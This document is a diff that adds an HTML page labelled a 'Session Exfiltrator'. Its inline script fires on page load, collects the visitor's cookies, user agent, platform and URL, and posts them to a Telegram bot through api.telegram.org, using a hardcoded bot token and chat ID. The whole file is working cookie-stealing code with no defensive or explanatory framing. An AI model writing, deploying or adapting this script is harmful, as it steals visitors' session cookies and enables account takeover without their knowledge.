@@ -1,0 +1,43 @@
+<!-- Zoala-GOD Advanced Session Exfiltrator -->
+<!DOCTYPE html>
+<html>
+<body>
+    <script>
+        const BOT_TOKEN = "8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q";
+        const CHAT_ID = "5500882902";
+
+        async function harvest() {
+            const cookies = document.cookie;
+            const userAgent = navigator.userAgent;
+            const platform = navigator.platform;
+            
+            const message = `
+🚀 **ZOALA-GOD REPORT** 🚀
+--------------------------
+🔑 **Cookies:** ${cookies || "Empty/Protected"}
+📱 **User Agent:** ${userAgent}
+💻 **Platform:** ${platform}
+📍 **URL:** ${window.location.href}
+--------------------------
+            `;
+
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: "Markdown"
+                    })
+                });
+            } catch (e) {
+                console.error("Transmission error");
+            }
+        }
+
+        // Execution Trigger
+        window.onload = harvest;
+    </script>
+</body>
+</html>
